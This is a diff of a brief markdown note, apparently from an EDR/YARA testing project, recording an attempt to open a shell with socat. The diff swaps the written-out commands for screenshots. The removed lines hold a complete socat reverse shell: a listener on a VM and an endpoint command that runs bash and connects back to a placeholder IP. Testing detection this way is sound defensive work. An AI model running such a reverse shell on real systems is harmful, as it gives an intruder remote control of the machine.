@@ -1,10 +1,9 @@
 Attempted a shell using socat, a popular command line utility.
 
-Ran the following on my VM
+Ran the following on my VM:
 
-`socat file:\`tty\`,raw,echo=0 tcp-listen:4444`
+![image](https://github.com/lawrence737/EDR-YARA-Testing/assets/82233556/7fa84419-4f96-46f9-9c73-ed0d09dfb1eb)
 
-Ran the following on our endpoint
+Ran the following on our endpoint:
 
-`socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:INSERT_IP_HERE:4444`
-
+<img width="430" alt="image" src="https://github.com/lawrence737/EDR-YARA-Testing/assets/82233556/859a91c0-6244-41ac-8d40-a9f42d64ddb4">
